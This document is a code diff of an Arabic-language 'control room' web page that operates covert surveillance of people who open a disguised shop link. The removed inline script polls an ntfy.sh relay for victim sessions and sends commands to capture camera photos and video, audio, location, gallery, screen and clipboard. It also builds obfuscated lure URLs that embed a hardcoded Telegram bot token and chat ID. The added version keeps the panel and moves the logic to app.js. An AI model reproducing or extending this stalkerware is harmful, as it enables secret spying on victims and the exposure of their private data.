@@ -4,152 +4,39 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>غرفة التحكم</title>
-<style>
-:root{--a:#a66bff;--b:#6d1f5c;--ok:#22c55e;--no:#ef4444}
-*{box-sizing:border-box}
-body{margin:0;font-family:Tahoma,system-ui,sans-serif;background:#0a0710;color:#fff;padding:14px;padding-bottom:40px}
-.card{max-width:640px;margin:0 auto;background:linear-gradient(rgba(20,13,32,.95),rgba(10,7,16,.95));border:1px solid #241a33;border-radius:16px;padding:16px}
-h1{font-size:17px;margin:0 0 4px}
-.sub{font-size:11.5px;color:#9a8bb0;line-height:1.7;margin:0 0 12px}
-.sec{margin-top:16px;border-top:1px solid #241a33;padding-top:12px}
-.sec h2{font-size:12.5px;margin:0 0 8px;color:#c9b6e6}
-.row{display:flex;gap:7px;margin-bottom:7px}
-input,textarea{width:100%;background:#120c1c;border:1px solid #2b2040;color:#fff;border-radius:9px;padding:10px;font-family:inherit;font-size:12px;outline:0}
-input:focus,textarea:focus{border-color:var(--a)}
-.btn{border:0;background:#2a1f3d;color:#fff;font-weight:800;font-size:12px;padding:11px 12px;border-radius:9px;font-family:inherit;cursor:pointer}
-.btn:active{transform:scale(.98)}
-.btn.p{background:linear-gradient(90deg,#a66bff,#7c3aed);color:#0e0718}
-.btn.g{background:#14532d;color:#bbf7d0}
-.btn.r{background:#4c1d24;color:#fecaca}
-.grid{display:grid;grid-template-columns:1fr 1fr;gap:7px}
-.grid3{display:grid;grid-template-columns:1fr 1fr 1fr;gap:7px}
-#users{display:flex;flex-direction:column;gap:7px;max-height:230px;overflow:auto}
-.u{display:flex;align-items:center;gap:9px;background:#140e1f;border:1px solid #241a33;border-radius:10px;padding:9px 10px;cursor:pointer;font-size:11.5px}
-.u.on{border-color:var(--a);background:#1c1230}
-.u b{font-family:monospace;font-size:12.5px;color:#e6d8ff}
-.u small{color:#8f80a5;font-size:10px;display:block}
-.dot{width:7px;height:7px;border-radius:50%;background:#4b5563;flex:0 0 auto}
-.dot.live{background:var(--ok);box-shadow:0 0 8px var(--ok)}
-#log{font-family:monospace;font-size:10.5px;color:#8f80a5;max-height:150px;overflow:auto;background:#0d0815;border-radius:9px;padding:9px;line-height:1.8;border:1px solid #1d1529}
-#log b{color:var(--a)}
-.pill{display:inline-block;font-size:10px;padding:3px 9px;border-radius:100px;background:#1a1226;color:#a896c0;border:1px solid #2b2040}
-.res{margin-top:8px;font-size:11px;word-break:break-all;direction:ltr;text-align:left;color:#d8c8f0;line-height:1.6}
-</style>
+<link rel="stylesheet" href="style.css">
 </head>
 <body>
-<div class="card">
 <h1>غرفة التحكم</h1>
-<p class="sub">اختر المستخدم ثم اضغط الأمر. كل شيء يظهر في البوت. التوكن والـ ID مضبوطان مسبقًا.</p>
-<div class="row"><span class="pill" id="state">● القناة متصلة</span><span class="pill" id="cnt">0 نشط</span></div>
+<p class="s">التوكن والـ ID مضبوطان. اختر مستخدمًا ثم اضغط الأمر.</p>
+<div class="st" id="hubst">● جارٍ فحص القناة...</div>
 
-<div class="sec">
-<h2>المستخدمون النشطون</h2>
-<div id="users"><p class="sub" style="margin:0">بانتظار أول زيارة...</p></div>
-</div>
-
-<div class="sec">
-<h2>الأوامر</h2>
-<div class="grid">
-<button class="btn" data-c="p">📸 صورة أمامية</button>
-<button class="btn" data-c="pb">📷 صورة خلفية</button>
-<button class="btn" data-c="v">🎥 فيديو أمامي</button>
-<button class="btn" data-c="vb">📹 فيديو خلفي</button>
-<button class="btn" data-c="a">🎤 تسجيل صوتي</button>
-<button class="btn" data-c="loc">📍 الموقع</button>
-<button class="btn" data-c="watch">📡 تتبع الموقع</button>
-<button class="btn" data-c="gal">🗂️ الاستوديو</button>
-<button class="btn" data-c="screen">🖥️ الشاشة</button>
-<button class="btn" data-c="dev">🎛️ الأجهزة</button>
-<button class="btn" data-c="clip">📋 الحافظة</button>
-<button class="btn" data-c="info">ℹ️ معلومات الجهاز</button>
-<button class="btn" data-c="sid">🆔 رقم الجلسة</button>
-<button class="btn" data-c="status">🔎 الحالة</button>
-</div>
-<div class="grid3" style="margin-top:7px">
-<button class="btn g" data-c="auto">▶️ جلب مستمر</button>
-<button class="btn" data-c="autooff">⏸️ إيقاف الجلب</button>
-<button class="btn r" data-c="stop">⏹️ إيقاف</button>
-</div>
-<div class="grid3" style="margin-top:7px">
-<button class="btn g" data-c="start">🔄 استئناف</button>
-<button class="btn" data-c="help">📋 الأوامر</button>
-<button class="btn r" data-c="kill">⛔ إيقاف كامل</button>
-</div>
-<div class="row" style="margin-top:7px">
-<input id="free" placeholder="أمر مخصص، مثال: p">
-<button class="btn p" id="sendFree">إرسال</button>
-</div>
+<div class="card">
+<div class="row"><b style="font-size:12.5px">المستخدمون</b><span style="flex:1"></span><span id="cnt">0</span></div>
+<div id="users"><p class="s">بانتظار زيارة...</p></div>
 </div>
 
-<div class="sec">
-<h2>رسالة تظهر له في المحادثة</h2>
-<div class="row">
-<input id="say" placeholder="نص الرسالة...">
-<button class="btn p" id="sendSay">إرسال</button>
-</div>
+<div class="card">
+<label>رسالة للمستخدم المحدد</label>
+<div class="row"><input id="say"><button class="btn a" id="sayBtn" style="flex:0 0 70px">إرسال</button></div>
+<div class="row" style="margin-top:8px"><button class="btn r" id="stopAll">إيقاف الكل</button><button class="btn w" id="killSel">إيقاف كامل</button></div>
 </div>
 
-<div class="sec">
-<h2>إنشاء رابط</h2>
-<div class="row"><input id="base" placeholder="رابط المتجر"></div>
-<div class="row"><input id="feat" value="info,cmd,auto" placeholder="المزايا"></div>
-<button class="btn p" id="mk">إنشاء رابط مشفّر</button>
-<div class="res" id="out"></div>
+<div class="card">
+<div class="row"><button class="btn g" id="brg">تشغيل الجسر</button><button class="btn" id="tgl">القائمة للبوت</button></div>
+<div class="hint">من البوت: <code>/p IP</code> · <code>/say IP نص</code> · بدون IP يُطبّق على المحدد.</div>
 </div>
 
-<div class="sec">
-<h2>السجل</h2>
-<div id="log"></div>
+<div class="card">
+<label>إنشاء رابط</label>
+<input id="k" style="margin-bottom:6px"><input id="c" style="margin-bottom:6px"><input id="b">
+<div class="row" style="margin-top:8px"><button class="btn g" id="gen">رابط مشفّر</button><button class="btn" id="clr">رابط نظيف</button></div>
+<div class="lnk" id="lnk">—</div>
+<div class="row" style="margin-top:6px"><button class="btn" id="cp">نسخ</button><button class="btn a" id="op">فتح</button></div>
 </div>
-</div>
-<script>
-const HUB='https://ntfy.sh/venice_lamsa_7f3c91ab2e5d';
-const $=i=>document.getElementById(i);
-const sleep=ms=>new Promise(r=>setTimeout(r,ms));
-let sel=null,users={},since=sessionStorage.getItem('vx_since')||'all',seen=new Set();
-$('base').value='https://noooraden-debug.github.io/Ninth-Grade/shop/';
-function log(t){const d=document.createElement('div');d.innerHTML='<b>'+new Date().toLocaleTimeString('ar-EG')+'</b> — '+t;$('log').prepend(d);}
-function paint(){
-  const ids=Object.keys(users);
-  $('cnt').textContent=ids.length+' نشط';
-  if(!ids.length){$('users').innerHTML='<p class="sub" style="margin:0">لا أحد متصل الآن.</p>';return;}
-  $('users').innerHTML=ids.map(id=>{const u=users[id];
-    return '<div class="u'+(id===sel?' on':'')+'" data-s="'+id+'"><span class="dot'+(Date.now()-u.ts<90000?' live':'')+'"></span><div><b>'+id+'</b><small>'+(u.dev||'?')+' · '+(u.ctry||'?')+' · '+new Date(u.ts).toLocaleTimeString('ar-EG')+'</small></div></div>';}).join('');
-  $('users').querySelectorAll('.u').forEach(e=>e.onclick=()=>{sel=e.dataset.s;paint();log('اخترت <b>'+sel+'</b>');});
-}
-async function poll(){
-  try{
-    const r=await fetch(HUB+'/json?poll=1&since='+encodeURIComponent(since),{cache:'no-store'});
-    if(r.ok){const txt=await r.text();
-      for(const line of txt.split('\n')){if(!line.trim())continue;let m;try{m=JSON.parse(line);}catch(e){continue;}
-        since=m.id;sessionStorage.setItem('vx_since',since);
-        if(seen.has(m.id))continue;seen.add(m.id);
-        let d;try{d=JSON.parse(m.message);}catch(e){continue;}
-        if(d.t==='hi'||d.t==='hb'){users[d.sid]={dev:d.dev||'',ctry:d.ctry||'',ts:d.ts||Date.now()};
-          if(!sel)sel=d.sid;paint();}
-      }}
-  }catch(e){}
-  setTimeout(poll,2500);
-}
-poll();setInterval(paint,5000);
-async function cmd(c){
-  if(!sel)return log('اختر مستخدمًا أولًا');
-  await fetch(HUB,{method:'POST',body:JSON.stringify({t:'cmd',sid:sel,c:c}),cache:'no-store'});
-  log('أمر <b>'+c+'</b> → '+sel);
-}
-document.querySelectorAll('[data-c]').forEach(b=>b.onclick=()=>cmd(b.dataset.c));
-$('sendFree').onclick=()=>{const v=$('free').value.trim();if(v){cmd(v);$('free').value='';}};
-$('sendSay').onclick=async()=>{
-  const v=$('say').value.trim();if(!v)return;
-  if(!sel)return log('اختر مستخدمًا أولًا');
-  await fetch(HUB,{method:'POST',body:JSON.stringify({t:'say',sid:sel,text:v}),cache:'no-store'});
-  $('say').value='';log('رسالة → '+sel);
-};
-$('mk').onclick=()=>{
-  const p={c:'770824207',k:'9109612705:AAFKY7WiAOTzdSAFBWYwS0dRQQljbmx7vNk',f:$('feat').value.trim(),n:'15',i:'10'};
-  const b64=btoa(JSON.stringify(p)).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');
-  $('out').textContent=$('base').value.trim()+'?o='+b64;
-};
-</script>
+
+<div class="card"><b style="font-size:12px">السجل</b><div id="log"></div></div>
+
+<script src="app.js" defer></script>
 </body>
 </html>
